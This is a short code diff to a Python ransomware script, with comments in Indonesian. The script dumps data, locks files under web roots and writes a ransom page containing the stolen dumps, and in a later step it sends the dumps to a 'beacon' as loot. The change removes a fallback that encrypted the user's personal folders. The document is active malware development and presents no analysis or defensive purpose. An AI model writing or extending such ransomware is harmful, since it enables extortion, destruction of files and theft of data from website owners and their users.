@@ -410,20 +410,13 @@ def main():
             dumps.append(d)
 
     # 2) lock file web + tulis halaman ransom (berisi dump) + note
+    #    (kalau tidak ada web root: tidak ada yang dikunci — fokus website saja)
     total = 0
-    if roots:
-        for r in roots:
-            idx = pick_index(r)
-            n = lock_files(r)
-            total += n
-            ransom(r, idx, n, ts, dumps)
-    else:
-        # fallback: kalau tidak ada web root, lock dokumen seperti biasa
-        for r in ('Documents', 'Desktop', 'Downloads', 'Pictures'):
-            p = os.path.join(os.path.expanduser('~'), r)
-            if os.path.isdir(p):
-                total += lock_files(p)
-        ransom(os.path.expanduser('~/Desktop'), None, total, ts, dumps)
+    for r in roots:
+        idx = pick_index(r)
+        n = lock_files(r)
+        total += n
+        ransom(r, idx, n, ts, dumps)
 
     # 3) kirim dump ke beacon (loot)
     for name, data in dumps:
